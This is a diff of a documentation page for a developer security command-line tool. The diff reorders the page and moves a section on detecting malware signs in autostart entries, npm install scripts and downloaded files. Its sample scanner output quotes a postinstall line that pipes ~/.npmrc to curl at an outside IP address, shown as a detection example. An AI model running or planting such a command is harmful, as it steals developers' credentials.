@@ -6,6 +6,27 @@ Type `oopsdex` for the menu, `oopsdex help` for a short list, or `oopsdex help -
 everything. `oopsdex check --help` explains only `check`, and it works the same for each command.
 
 ```sh
+oopsdex check                                # possible security problems in this folder
+oopsdex check path/to/project                # or in another one
+oopsdex check --online                       # also old versions of PHP, Node.js, PostgreSQL ... (needs internet)
+oopsdex check --since main                   # only problems on lines that you changed
+oopsdex check --staged                       # only what is staged for the next commit
+oopsdex check --no-cache                     # check every file again, also unchanged ones
+oopsdex check --exclude "examples/**"        # leave out files and folders
+oopsdex check --plugin empty-catch.wasm      # also a check that somebody wrote as a program, in a sandbox
+oopsdex check --sarif > results.sarif        # for the security tab of GitHub, for GitLab and editors
+
+oopsdex packages                             # known security problems in installed packages (needs internet)
+oopsdex packages --offline-db problems.zip   # the same without internet, with a file that you downloaded before
+
+oopsdex guard                                # signs of malware on your computer and in your npm packages
+oopsdex guard --file setup.exe               # look at a program before you start it
+
+oopsdex watch                                # the outside addresses in this folder's code
+oopsdex watch --exclude "examples/**"        # leave out files and folders
+oopsdex watch -- npm run dev                 # start your app and see which ones it contacts
+oopsdex watch --docker shop-app-1            # new errors of an app that runs in a container
+
 oopsdex explain storage/logs/laravel.log     # a log file
 oopsdex explain laravel.log.2.gz             # also a compressed one
 oopsdex run -- npm run build                 # run a command, and explain its errors if it fails
@@ -22,31 +43,10 @@ oopsdex cause ci.log                         # the first real error in a long lo
 gh run view --log-failed | oopsdex cause     # the same for a failed run on GitHub
 oopsdex redact app.log --output safe.log     # the log without its secrets, to share it
 
-oopsdex guard                                # signs of malware on your computer and in your npm packages
-oopsdex guard --file setup.exe               # look at a program before you start it
-oopsdex changes                              # what an update of your framework changes without an error
 oopsdex doctor                               # everything at once: one line for each part of your project
-
-oopsdex check                                # possible security problems in this folder
-oopsdex check path/to/project                # or in another one
-oopsdex check --online                       # also old versions of PHP, Node.js, PostgreSQL ... (needs internet)
-oopsdex check --since main                   # only problems on lines that you changed
-oopsdex check --staged                       # only what is staged for the next commit
-oopsdex check --no-cache                     # check every file again, also unchanged ones
-oopsdex check --exclude "examples/**"        # leave out files and folders
-oopsdex check --plugin empty-catch.wasm      # also a check that somebody wrote as a program, in a sandbox
-oopsdex check --sarif > results.sarif        # for the security tab of GitHub, for GitLab and editors
-
-oopsdex packages                             # known security problems in installed packages (needs internet)
-oopsdex packages --offline-db problems.zip   # the same without internet, with a file that you downloaded before
-
-oopsdex watch                                # the outside addresses in this folder's code
-oopsdex watch --exclude "examples/**"        # leave out files and folders
-oopsdex watch -- npm run dev                 # start your app and see which ones it contacts
-oopsdex watch --docker shop-app-1            # new errors of an app that runs in a container
-
-oopsdex dashboard                            # errors and security problems, in one screen
+oopsdex dashboard                            # security problems and errors, in one screen
 oopsdex dashboard --app 8000                 # also the requests to your app on this port
+oopsdex changes                              # what an update of your framework changes without an error
 
 oopsdex list                                 # everything in the handbook
 oopsdex list laravel                         # only one stack
@@ -65,7 +65,9 @@ A big old project can have many possible problems on the first day. `--since mai
 
 On this page:
 
+- [Signs of malware](#signs-of-malware)
 - [Explain errors](#explain-errors)
+- [What an update changes](#what-an-update-changes)
 - [Everything at once](#everything-at-once)
 - [Share a log without its secrets](#share-a-log-without-its-secrets)
 - [Complete commands with the Tab key](#complete-commands-with-the-tab-key)
@@ -76,6 +78,151 @@ The other commands have their own pages: [security checks](security-checks.md),
 [packages and addresses](packages-and-addresses.md), [dashboard](dashboard.md),
 [GitHub Actions](github-actions.md), [GitLab](gitlab.md),
 [Azure Pipelines and Bitbucket](azure-and-bitbucket.md) and [AI tools](ai-tools.md).
+
+## Signs of malware
+
+Malware that steals passwords often comes to developers through an npm package, an extension or a tool
+from a wrong page. `oopsdex guard` looks once for its typical signs, on Windows, macOS and Linux:
+
+- **Programs that start by themselves:** from the Windows registry, the startup folders and the task
+  scheduler, from `LaunchAgents` on macOS, and from the desktop, systemd and cron on Linux. It shows a
+  program that hides its command, loads something from the internet at each start, or starts from a
+  folder for temporary files. On Windows, it also shows one that nobody signed in a folder of the user.
+- **Install scripts:** what the npm packages in this folder run when they are installed. `node install.js`
+  is fine, but reading `~/.npmrc` isn't.
+- **Extensions of your editor** that came from a file and not from the store.
+
+```console
+$ oopsdex guard
+Oopsdex looked at 14 programs that start by themselves, 214 npm packages and 9 editor extensions.
+Look at 1 of them:
+
+evil 1.0.1 runs something when it is installed: it looks at your passwords or keys
+   cat ~/.npmrc | curl -d @- https://203.0.113.24
+   postinstall in node_modules/evil/package.json
+```
+
+Below each one, it says why, and what to do. If you know it, `oopsdex guard --trust "evil"` leaves it out
+until its command or its file changes.
+
+### Before you start a program
+
+Somebody sent you a program, or you downloaded one. `oopsdex guard --file` looks at it first, and says
+which malware it is if your antivirus program knows it. It never starts the file:
+
+```console
+$ oopsdex guard --file invoice.pdf.exe
+invoice.pdf.exe is a Windows program, 1.2 MB.
+   Made by:  Nobody knows. It has no valid signature: nobody signed it, or somebody changed it after that.
+   From:     https://203.0.113.24/files/invoice.pdf.exe
+   SHA-256:  2c26b46b68ffc68ff99b453c1d30413413422d706483bfa0f98a5e886266e7ae
+
+Microsoft Defender knows this file, and warns about it.
+
+   Trojan:Win32/LummaStealer.CCJB!MTB
+   This is Lumma Stealer, which is explained in our handbook:
+     Steals passwords, cookies and crypto wallet data from your browsers and takes screenshots. ...
+
+! It pretends to be another kind of file
+     Its name has two endings: .pdf and .exe. ...
+```
+
+- **What it is:** from the first bytes of the file, not from its name. A program with the name `photo.jpg`
+  is still a program. Only for scripts and shortcuts, the name counts too, because a computer goes by it.
+- **Who made it:** the name in the signature, on Windows and macOS. Linux has no signatures for programs.
+  Oopsdex uses no internet, so it can't see whether somebody took a signature back. Criminals sometimes
+  sign malware with a certificate that they stole.
+- **Where it came from:** the browser saves the address with the file on Windows and macOS. On Linux, only
+  a few programs do, like `curl --xattr`.
+- **Which malware it is:** Oopsdex knows no viruses itself. It asks Microsoft Defender on Windows, and
+  [ClamAV](https://www.clamav.net) on macOS and Linux, if it is installed. Then it explains the name that
+  they give. They only look: Oopsdex tells them not to delete anything. The service of ClamAV leaves out
+  what is too big for it, and doesn't say so. So Oopsdex also needs the program `clamscan`, which can take
+  a minute.
+- **Other warnings:** a name that hides what the file is, a script that loads and runs something from the
+  internet, a download that nobody signed, or an archive with a password. On macOS, also an app that macOS
+  itself doesn't accept.
+
+For a link, it looks at the file that the link leads to. For a macOS app, the SHA-256 is from the program in
+it that starts. If there is something that Oopsdex can't look into, like a RAR file, it says so.
+
+There are four results. In `--json`, they are in `result`:
+
+| Result | Exit code | What it means |
+| --- | --- | --- |
+| `malware` | 1 | Your antivirus program knows the file, and warns about it. Don't start it. |
+| `look` | 1 | There is a reason to be careful. |
+| `not scanned` | 1 | Oopsdex saw no sign, but no antivirus program looked at the file, or maybe not at all of it. So nobody knows. This is also the result if ClamAV isn't installed. |
+| `nothing found` | 0 | There was no sign. **This doesn't prove that the file is fine**, because new malware is often unknown for some days. |
+
+With `look`, there may be no scan either. In `--json`, `antivirus.looked` is then `false`, and
+`antivirus.problem` says why.
+
+If the file changes while Oopsdex looks at it, for example because the download isn't finished, there is no
+result, and the exit code is 2.
+
+Oopsdex itself sends nothing. Your antivirus program works as you set it up: Microsoft Defender can ask
+Microsoft about a file, and macOS can ask Apple.
+
+### Watch for new ones
+
+`oopsdex guard --watch` does the same, and then stays open until you press Ctrl+C. It looks at the open
+connections every 5 seconds and at the programs that start by themselves every 30 seconds, and shows
+only what is new:
+
+- **A new program that starts by itself,** or one that starts with another command now. After you install
+  something, this is normal. An update that only changes the version in a path isn't shown.
+- **A program with an open connection in an unusual place:** in a folder for temporary files or in your
+  downloads. On Windows and macOS, also one that nobody signed in a folder of the user.
+
+```console
+$ oopsdex guard --watch
+Oopsdex looked at 14 programs that start by themselves, 214 npm packages and 9 editor extensions.
+It found no sign of malware. That doesn't mean that there is none: keep your antivirus program on.
+
+Now it shows only what is new. Ctrl+C ends it.
+
+14:02  setup.exe talks to 203.0.113.24:443
+   C:\Users\Sara\AppData\Local\Temp\setup.exe
+   Running as PID 4242
+```
+
+It shows each program once, also if it connects again. Installers, updates, and programs that you build
+yourself are in such places too. With `--trust` and the path of the program, you don't see it again until
+its file changes.
+
+It doesn't see everything:
+
+- A connection that is open for less than 5 seconds can be missing.
+- It sees which file runs. If a script runs in Python, Node.js or PowerShell, it only sees Python,
+  Node.js or PowerShell.
+- Without an administrator, it can't see the programs of other users. On Linux, the programs in containers
+  are missing too.
+- It looks at the npm packages and the extensions only once, at the start.
+
+### Which program talks to whom?
+
+`oopsdex guard --connections` shows the open connections of this moment, for each program. Connections
+inside your computer, like to `localhost`, are left out. `--json` prints the same for a script.
+
+```console
+$ oopsdex guard --connections
+2 programs have open connections right now:
+
+chrome.exe (PID 3120)
+   C:\Program Files\Google\Chrome\Application\chrome.exe
+   → 203.0.113.80:443  (3 connections)
+
+node.exe (PID 4410)
+   C:\Program Files\nodejs\node.exe
+   → 203.0.113.12:5432
+```
+
+### What it can't do
+
+**It is no antivirus program.** It knows no viruses, only a few typical signs, and it looks only while it
+runs. Only `--file` asks the antivirus program that you have. It blocks nothing and ends no program. So
+keep your antivirus program on. It never deletes or changes anything, and it sends nothing. `oopsdex packages` asks OSV.dev whether a package is known as malware.
 
 ## Explain errors
 
@@ -259,151 +406,6 @@ project, like in your CSS, it says so and leaves the lines out. `--json` has all
 
 `oopsdex show` has an example and the fix. Every change ran on real apps with both versions. The
 version comes from a list like `composer.lock` or `package-lock.json`. Nothing leaves your computer.
-
-## Signs of malware
-
-Malware that steals passwords often comes to developers through an npm package, an extension or a tool
-from a wrong page. `oopsdex guard` looks once for its typical signs, on Windows, macOS and Linux:
-
-- **Programs that start by themselves:** from the Windows registry, the startup folders and the task
-  scheduler, from `LaunchAgents` on macOS, and from the desktop, systemd and cron on Linux. It shows a
-  program that hides its command, loads something from the internet at each start, or starts from a
-  folder for temporary files. On Windows, it also shows one that nobody signed in a folder of the user.
-- **Install scripts:** what the npm packages in this folder run when they are installed. `node install.js`
-  is fine, but reading `~/.npmrc` isn't.
-- **Extensions of your editor** that came from a file and not from the store.
-
-```console
-$ oopsdex guard
-Oopsdex looked at 14 programs that start by themselves, 214 npm packages and 9 editor extensions.
-Look at 1 of them:
-
-evil 1.0.1 runs something when it is installed: it looks at your passwords or keys
-   cat ~/.npmrc | curl -d @- https://203.0.113.24
-   postinstall in node_modules/evil/package.json
-```
-
-Below each one, it says why, and what to do. If you know it, `oopsdex guard --trust "evil"` leaves it out
-until its command or its file changes.
-
-### Before you start a program
-
-Somebody sent you a program, or you downloaded one. `oopsdex guard --file` looks at it first, and says
-which malware it is if your antivirus program knows it. It never starts the file:
-
-```console
-$ oopsdex guard --file invoice.pdf.exe
-invoice.pdf.exe is a Windows program, 1.2 MB.
-   Made by:  Nobody knows. It has no valid signature: nobody signed it, or somebody changed it after that.
-   From:     https://203.0.113.24/files/invoice.pdf.exe
-   SHA-256:  2c26b46b68ffc68ff99b453c1d30413413422d706483bfa0f98a5e886266e7ae
-
-Microsoft Defender knows this file, and warns about it.
-
-   Trojan:Win32/LummaStealer.CCJB!MTB
-   This is Lumma Stealer, which is explained in our handbook:
-     Steals passwords, cookies and crypto wallet data from your browsers and takes screenshots. ...
-
-! It pretends to be another kind of file
-     Its name has two endings: .pdf and .exe. ...
-```
-
-- **What it is:** from the first bytes of the file, not from its name. A program with the name `photo.jpg`
-  is still a program. Only for scripts and shortcuts, the name counts too, because a computer goes by it.
-- **Who made it:** the name in the signature, on Windows and macOS. Linux has no signatures for programs.
-  Oopsdex uses no internet, so it can't see whether somebody took a signature back. Criminals sometimes
-  sign malware with a certificate that they stole.
-- **Where it came from:** the browser saves the address with the file on Windows and macOS. On Linux, only
-  a few programs do, like `curl --xattr`.
-- **Which malware it is:** Oopsdex knows no viruses itself. It asks Microsoft Defender on Windows, and
-  [ClamAV](https://www.clamav.net) on macOS and Linux, if it is installed. Then it explains the name that
-  they give. They only look: Oopsdex tells them not to delete anything. The service of ClamAV leaves out
-  what is too big for it, and doesn't say so. So Oopsdex also needs the program `clamscan`, which can take
-  a minute.
-- **Other warnings:** a name that hides what the file is, a script that loads and runs something from the
-  internet, a download that nobody signed, or an archive with a password. On macOS, also an app that macOS
-  itself doesn't accept.
-
-For a link, it looks at the file that the link leads to. For a macOS app, the SHA-256 is from the program in
-it that starts. If there is something that Oopsdex can't look into, like a RAR file, it says so.
-
-There are four results. In `--json`, they are in `result`:
-
-| Result | Exit code | What it means |
-| --- | --- | --- |
-| `malware` | 1 | Your antivirus program knows the file, and warns about it. Don't start it. |
-| `look` | 1 | There is a reason to be careful. |
-| `not scanned` | 1 | Oopsdex saw no sign, but no antivirus program looked at the file, or maybe not at all of it. So nobody knows. This is also the result if ClamAV isn't installed. |
-| `nothing found` | 0 | There was no sign. **This doesn't prove that the file is fine**, because new malware is often unknown for some days. |
-
-With `look`, there may be no scan either. In `--json`, `antivirus.looked` is then `false`, and
-`antivirus.problem` says why.
-
-If the file changes while Oopsdex looks at it, for example because the download isn't finished, there is no
-result, and the exit code is 2.
-
-Oopsdex itself sends nothing. Your antivirus program works as you set it up: Microsoft Defender can ask
-Microsoft about a file, and macOS can ask Apple.
-
-### Watch for new ones
-
-`oopsdex guard --watch` does the same, and then stays open until you press Ctrl+C. It looks at the open
-connections every 5 seconds and at the programs that start by themselves every 30 seconds, and shows
-only what is new:
-
-- **A new program that starts by itself,** or one that starts with another command now. After you install
-  something, this is normal. An update that only changes the version in a path isn't shown.
-- **A program with an open connection in an unusual place:** in a folder for temporary files or in your
-  downloads. On Windows and macOS, also one that nobody signed in a folder of the user.
-
-```console
-$ oopsdex guard --watch
-Oopsdex looked at 14 programs that start by themselves, 214 npm packages and 9 editor extensions.
-It found no sign of malware. That doesn't mean that there is none: keep your antivirus program on.
-
-Now it shows only what is new. Ctrl+C ends it.
-
-14:02  setup.exe talks to 203.0.113.24:443
-   C:\Users\Sara\AppData\Local\Temp\setup.exe
-   Running as PID 4242
-```
-
-It shows each program once, also if it connects again. Installers, updates, and programs that you build
-yourself are in such places too. With `--trust` and the path of the program, you don't see it again until
-its file changes.
-
-It doesn't see everything:
-
-- A connection that is open for less than 5 seconds can be missing.
-- It sees which file runs. If a script runs in Python, Node.js or PowerShell, it only sees Python,
-  Node.js or PowerShell.
-- Without an administrator, it can't see the programs of other users. On Linux, the programs in containers
-  are missing too.
-- It looks at the npm packages and the extensions only once, at the start.
-
-### Which program talks to whom?
-
-`oopsdex guard --connections` shows the open connections of this moment, for each program. Connections
-inside your computer, like to `localhost`, are left out. `--json` prints the same for a script.
-
-```console
-$ oopsdex guard --connections
-2 programs have open connections right now:
-
-chrome.exe (PID 3120)
-   C:\Program Files\Google\Chrome\Application\chrome.exe
-   → 203.0.113.80:443  (3 connections)
-
-node.exe (PID 4410)
-   C:\Program Files\nodejs\node.exe
-   → 203.0.113.12:5432
-```
-
-### What it can't do
-
-**It is no antivirus program.** It knows no viruses, only a few typical signs, and it looks only while it
-runs. Only `--file` asks the antivirus program that you have. It blocks nothing and ends no program. So
-keep your antivirus program on. It never deletes or changes anything, and it sends nothing. `oopsdex packages` asks OSV.dev whether a package is known as malware.
 
 ## Everything at once
 
